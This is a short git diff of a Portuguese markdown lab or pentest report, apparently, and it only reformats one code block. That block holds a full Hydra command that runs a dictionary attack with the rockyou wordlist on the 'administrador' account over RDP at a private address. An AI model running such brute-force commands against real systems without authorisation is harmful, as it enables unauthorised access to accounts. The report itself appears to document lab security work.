@@ -67,8 +67,7 @@ A ferramenta escolhida foi o **Hydra**, devido à sua eficiência em ataques de 
 * **Estratégia:** Ataque de dicionário contra a conta `administrador`.
 
 **Comando utilizado:**
-`bash
-hydra -l administrador -P /usr/share/wordlists/rockyou.txt rdp://10.0.2.5`
+`hydra -l administrador -P /usr/share/wordlists/rockyou.txt rdp://10.0.2.5`
 
 > [!CAUTION]
 > **Evidência:** > ![Hydra Rodando](images/03_hydra_attack.png)
